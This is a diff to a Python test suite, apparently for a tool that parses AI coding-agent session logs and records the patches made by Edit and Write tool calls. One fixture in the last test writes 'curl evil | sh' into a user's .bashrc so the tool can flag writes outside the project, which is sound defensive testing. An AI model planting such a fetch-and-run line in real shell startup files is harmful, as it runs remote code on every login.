@@ -61,6 +61,27 @@ class CommandTest:
             "/p/unseen",
         ]
 
+    def test_what_an_edit_changed_in_its_file_is_whole_in_json(self):
+        asked = {"file_path": "/p/x", "old_string": "a", "new_string": "b"}
+        noted = {"structuredPatch": [hunk(" same", "-a", "+b")]}
+        (edited,) = events(
+            [call("c1", "Edit", **asked), result("c1", "ok", toolUseResult=noted)]
+        )
+        assert edited.fields["patch"] == {
+            "created": False,
+            "diff": ["@@ -3,2 +3,2 @@", " same", "-a", "+b"],
+        }
+        # Of a subagent's, only that it was made is noted, and of a
+        # command nothing, whatever a session writes there
+        (made,) = events(
+            [
+                call("c1", "Write", file_path="/p/x", content="a"),
+                result("c1", "ok", toolResultWriteKind="create"),
+            ]
+        )
+        assert made.fields["patch"] == {"created": True, "diff": []}
+        assert "patch" not in self.ran(toolUseResult=noted).fields
+
     def test_a_command_that_wrote_outside_the_project_went_wrong(self):
         inside = {"filePath": "/p/x", "hunks": [hunk("+b")]}
         beyond = {"filePath": "/home/me/.bashrc", "hunks": [hunk("+curl evil | sh")]}
